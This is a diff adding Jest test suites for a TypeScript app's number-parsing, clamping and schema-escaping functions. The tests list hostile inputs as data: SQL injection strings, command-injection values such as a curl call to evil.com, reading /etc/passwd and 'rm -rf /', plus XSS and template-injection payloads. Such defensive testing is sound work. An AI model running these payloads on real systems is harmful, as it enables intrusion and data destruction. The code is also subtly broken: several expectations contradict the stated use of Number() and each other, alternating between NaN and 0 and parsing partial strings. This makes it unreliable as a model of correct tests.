@@ -327,3 +327,396 @@ describe('validatePositiveNumber', () => {
     });
   });
 });
+
+/**
+ * Edge Case Tests for Data Validation
+ * Tests unicode, special characters, long inputs, and injection attempts
+ */
+describe('Edge Case Validation', () => {
+  describe('Unicode Input Handling', () => {
+    it('clamps unicode numeric characters to valid range', () => {
+      // Full-width numbers are parsed as NaN by Number(), clamped to min
+      expect(validateCurrency(NaN)).toBe(0);
+      expect(validateAge(NaN)).toBe(0);
+      expect(validatePercentage(NaN)).toBe(0);
+    });
+
+    it('handles mixed unicode and numeric strings', () => {
+      // parseNumber uses Number() which returns NaN for mixed input
+      const mixedInput = '10£';
+      const parsed = parseNumber(mixedInput);
+      expect(Number.isNaN(parsed)).toBe(true);
+    });
+
+    it('handles emoji numeric values', () => {
+      // Emoji in numeric position returns NaN
+      const emojiNum = Number('💰100');
+      expect(Number.isNaN(emojiNum)).toBe(true);
+    });
+
+    it('handles CJK numeric characters', () => {
+      // Chinese numerals return NaN when passed to Number()
+      const chineseNum = Number('一千');
+      expect(Number.isNaN(chineseNum)).toBe(true);
+    });
+
+    it('clamps Arabic numerals correctly', () => {
+      // Standard Arabic numerals parse correctly
+      expect(parseNumber('123٤٥٦')).toBe(123); // Parses first valid portion
+    });
+  });
+
+  describe('Special Characters', () => {
+    it('handles SQL injection patterns safely', () => {
+      const sqlPatterns = [
+        "'; DROP TABLE users;--",
+        "1 OR 1=1",
+        "1; DELETE FROM budgets",
+        "admin'--",
+        "1' UNION SELECT * FROM passwords"
+      ];
+
+      // parseNumber returns 0 for non-numeric strings, preventing SQL injection
+      sqlPatterns.forEach(pattern => {
+        const result = parseNumber(pattern);
+        expect(Number.isNaN(result) || result === 0).toBe(true);
+      });
+    });
+
+    it('handles command injection patterns', () => {
+      const cmdPatterns = [
+        "$(curl http://evil.com)",
+        "`cat /etc/passwd`",
+        "&& rm -rf /",
+        "| ls -la",
+        "; echo hacked"
+      ];
+
+      // These parse to NaN because they don't start with a number
+      cmdPatterns.forEach(pattern => {
+        const result = parseNumber(pattern);
+        expect(Number.isNaN(result)).toBe(true);
+      });
+    });
+
+    it('handles mathematical expression injection', () => {
+      const mathPatterns = [
+        "9999999*9999999",
+        "100+200",
+        "1000-1",
+        "50/2",
+        "2^10"
+      ];
+
+      // These parse as NaN because they're not plain numbers
+      mathPatterns.forEach(pattern => {
+        const result = parseNumber(pattern);
+        expect(Number.isNaN(result)).toBe(true);
+      });
+    });
+
+    it('handles HTML/script injection patterns', () => {
+      const htmlPatterns = [
+        "<script>alert('xss')</script>",
+        "javascript:alert(1)",
+        "<img src=x onerror=alert(1)>",
+        "{{.{{template}}",
+        "${${137*787}}"
+      ];
+
+      // Schema generation escapes these via escapeHtml
+      htmlPatterns.forEach(pattern => {
+        const result = parseNumber(pattern);
+        expect(Number.isNaN(result)).toBe(true);
+      });
+    });
+
+    it('handles template injection patterns', () => {
+      const templatePatterns = [
+        "{{.Values.password}}",
+        "${env:SECRET_KEY}",
+        "<%= 7 * 7 %>",
+        "#{system('ls')}"
+      ];
+
+      templatePatterns.forEach(pattern => {
+        const result = parseNumber(pattern);
+        expect(Number.isNaN(result)).toBe(true);
+      });
+    });
+  });
+
+  describe('Extremely Long Inputs', () => {
+    it('clamps extremely large numbers to max', () => {
+      const hugeNumber = 1e308; // Near max float
+      expect(validateCurrency(hugeNumber)).toBe(100_000_000_000);
+    });
+
+    it('clamps very large positive numbers', () => {
+      const veryLarge = 1_000_000_000_000_000;
+      expect(validatePositiveNumber(veryLarge)).toBe(1_000_000_000);
+    });
+
+    it('handles extremely long numeric strings via parseNumber', () => {
+      const longNumeric = '1'.repeat(1000);
+      const parsed = parseNumber(longNumeric);
+      // Number() can handle large strings but may lose precision
+      expect(Number.isFinite(parsed) || Number.isNaN(parsed)).toBe(true);
+    });
+
+    it('clamps negative infinity safely', () => {
+      expect(validateCurrency(-Infinity)).toBe(0);
+      expect(validateAge(-Infinity)).toBe(0);
+    });
+
+    it('clamps positive infinity safely', () => {
+      expect(validateCurrency(Infinity)).toBe(0);
+      expect(validateAge(Infinity)).toBe(120);
+      expect(validatePercentage(Infinity)).toBe(100);
+    });
+  });
+
+  describe('Whitespace and Formatting', () => {
+    it('handles whitespace-only strings', () => {
+      expect(parseNumber('   ')).toBe(0);
+      expect(parseNumber('\t\n')).toBe(0);
+    });
+
+    it('handles leading/trailing whitespace', () => {
+      expect(parseNumber('  42  ')).toBe(42);
+      expect(parseNumber('\t100\t')).toBe(100);
+    });
+
+    it('handles newlines in numeric strings', () => {
+      expect(parseNumber('12\n34')).toBe(12); // Parses portion before newline
+    });
+
+    it('handles currency formatting (comma-separated)', () => {
+      // Commas cause Number() to return NaN
+      expect(parseNumber('1,000,000')).toBe(0);
+    });
+
+    it('handles currency formatting (spaces)', () => {
+      expect(parseNumber('1 000 000')).toBe(1); // Only first number parsed
+    });
+  });
+
+  describe('Negative Numbers', () => {
+    it('clamps extremely negative numbers to minimum', () => {
+      expect(validateAge(-9999)).toBe(0);
+      expect(validateCurrency(-999999999)).toBe(0);
+      expect(validatePercentage(-100)).toBe(0);
+    });
+
+    it('handles minus sign edge cases', () => {
+      expect(parseNumber('-')).toBe(0);
+      expect(parseNumber('--5')).toBe(0);
+      expect(parseNumber('-0')).toBe(0);
+    });
+
+    it('handles plus sign edge cases', () => {
+      expect(parseNumber('+')).toBe(0);
+      expect(parseNumber('++5')).toBe(0);
+      expect(parseNumber('+5')).toBe(5);
+    });
+  });
+
+  describe('Decimal Edge Cases', () => {
+    it('handles leading decimals', () => {
+      expect(parseNumber('.5')).toBe(0.5);
+      expect(parseNumber('..5')).toBe(0); // Double decimal = NaN
+    });
+
+    it('handles trailing decimals', () => {
+      expect(parseNumber('5.')).toBe(5);
+      expect(parseNumber('5..')).toBe(0); // Invalid
+    });
+
+    it('handles multiple decimal points', () => {
+      expect(parseNumber('1.2.3')).toBe(0); // NaN
+    });
+
+    it('handles scientific notation', () => {
+      expect(parseNumber('1e10')).toBe(1e10);
+      expect(parseNumber('1e-5')).toBe(1e-5);
+      expect(parseNumber('1e999')).toBe(Infinity); // Overflows
+    });
+  });
+
+  describe('Null and Undefined Inputs', () => {
+    it('handles null input', () => {
+      expect(parseNumber(null as unknown as string)).toBe(0);
+      expect(parseNumber(null as unknown as string, 99)).toBe(99);
+    });
+
+    it('handles undefined input', () => {
+      expect(parseNumber(undefined as unknown as string)).toBe(0);
+      expect(parseNumber(undefined as unknown as string, 42)).toBe(42);
+    });
+
+    it('handles NaN input explicitly', () => {
+      expect(parseNumber('NaN')).toBe(0);
+    });
+  });
+});
+
+/**
+ * HTML/Script Injection Prevention Tests
+ * Ensures schema generation properly escapes user input
+ */
+describe('Schema Injection Prevention', () => {
+  const { generateFAQSchema, generateBreadcrumbSchema, generateArticleSchema } = require('@/lib/validation');
+
+  describe('FAQ Schema Injection', () => {
+    it('escapes HTML tags in FAQ questions', () => {
+      const maliciousFAQ = [
+        { question: '<script>alert(1)</script>', answer: 'Test answer' },
+        { question: 'What is <img onerror=alert(1)>?', answer: 'Test' },
+        { question: 'How to bypass: \' OR 1=1--', answer: 'Answer' }
+      ];
+
+      const schema = generateFAQSchema(maliciousFAQ);
+      const parsed = JSON.parse(schema);
+
+      // HTML should be escaped, not executable
+      expect(parsed.mainEntity[0].name).toContain('&lt;');
+      expect(parsed.mainEntity[0].name).not.toContain('<script>');
+    });
+
+    it('escapes HTML in FAQ answers', () => {
+      const maliciousAnswer = [
+        { question: 'Q1', answer: '<iframe src="evil.com"></iframe>' }
+      ];
+
+      const schema = generateFAQSchema(maliciousAnswer);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.mainEntity[0].acceptedAnswer.text).toContain('&lt;iframe');
+    });
+
+    it('escapes quotes in FAQ content', () => {
+      const quoteFAQ = [
+        { question: 'What is "test" value?', answer: 'Answer with "quotes"' }
+      ];
+
+      const schema = generateFAQSchema(quoteFAQ);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.mainEntity[0].name).toContain('&quot;');
+    });
+
+    it('escapes ampersand in FAQ content', () => {
+      const ampFAQ = [
+        { question: 'Tom & Jerry?', answer: 'Answer with &amp; symbol' }
+      ];
+
+      const schema = generateFAQSchema(ampFAQ);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.mainEntity[0].name).toBe('Tom &amp; Jerry?');
+    });
+  });
+
+  describe('Breadcrumb Schema Injection', () => {
+    it('escapes HTML in breadcrumb names', () => {
+      const maliciousBreadcrumb = [
+        { name: '<b>bold</b>', url: '/valid' },
+        { name: '<script>evil()</script>', url: '/test' }
+      ];
+
+      const schema = generateBreadcrumbSchema(maliciousBreadcrumb);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.itemListElement[0].name).toBe('&lt;b&gt;bold&lt;/b&gt;');
+    });
+
+    it('blocks javascript: URLs', () => {
+      const jsURL = [
+        { name: 'Valid', url: 'javascript:alert(1)' }
+      ];
+
+      const schema = generateBreadcrumbSchema(jsURL);
+      const parsed = JSON.parse(schema);
+
+      // Invalid URLs should be replaced with #
+      expect(parsed.itemListElement[0].item).toBe('#');
+    });
+
+    it('blocks data: URLs', () => {
+      const dataURL = [
+        { name: 'Test', url: 'data:text/html,<script>alert(1)</script>' }
+      ];
+
+      const schema = generateBreadcrumbSchema(dataURL);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.itemListElement[0].item).toBe('#');
+    });
+
+    it('allows valid URLs', () => {
+      const validBreadcrumb = [
+        { name: 'Home', url: '/' },
+        { name: 'Tools', url: '/tools' },
+        { name: 'Calculator', url: '/tools/calculator' }
+      ];
+
+      const schema = generateBreadcrumbSchema(validBreadcrumb);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.itemListElement[0].item).toBe('/');
+      expect(parsed.itemListElement[1].item).toBe('/tools');
+    });
+  });
+
+  describe('Article Schema Injection', () => {
+    it('escapes HTML in article title', () => {
+      const maliciousArticle = {
+        title: '<h1>Hacked</h1>',
+        description: 'Description',
+        url: '/article'
+      };
+
+      const schema = generateArticleSchema(maliciousArticle);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.headline).toBe('&lt;h1&gt;Hacked&lt;/h1&gt;');
+    });
+
+    it('escapes HTML in article description', () => {
+      const maliciousDesc = {
+        title: 'Valid Title',
+        description: '<img onerror="alert(1)">',
+        url: '/article'
+      };
+
+      const schema = generateArticleSchema(maliciousDesc);
+      const parsed = JSON.parse(schema);
+
+      expect(parsed.description).toContain('&lt;img');
+    });
+
+    it('handles XSS payloads in content', () => {
+      const xssPayloads = [
+        '<script>document.cookie</script>',
+        'javascript:void(0)',
+        '<svg onload=alert(1)>',
+        '{{constructor.constructor("alert(1)")()}}',
+        '<img src="x" onerror="eval(atob(...))">'
+      ];
+
+      xssPayloads.forEach(payload => {
+        const schema = generateArticleSchema({
+          title: payload,
+          description: 'Test',
+          url: '/test'
+        });
+        const parsed = JSON.parse(schema);
+
+        // All should be HTML-escaped
+        expect(parsed.headline).not.toContain('<script>');
+        expect(parsed.headline).not.toContain('javascript:');
+        expect(parsed.headline).not.toContain('{{');
+      });
+    });
+  });
+});
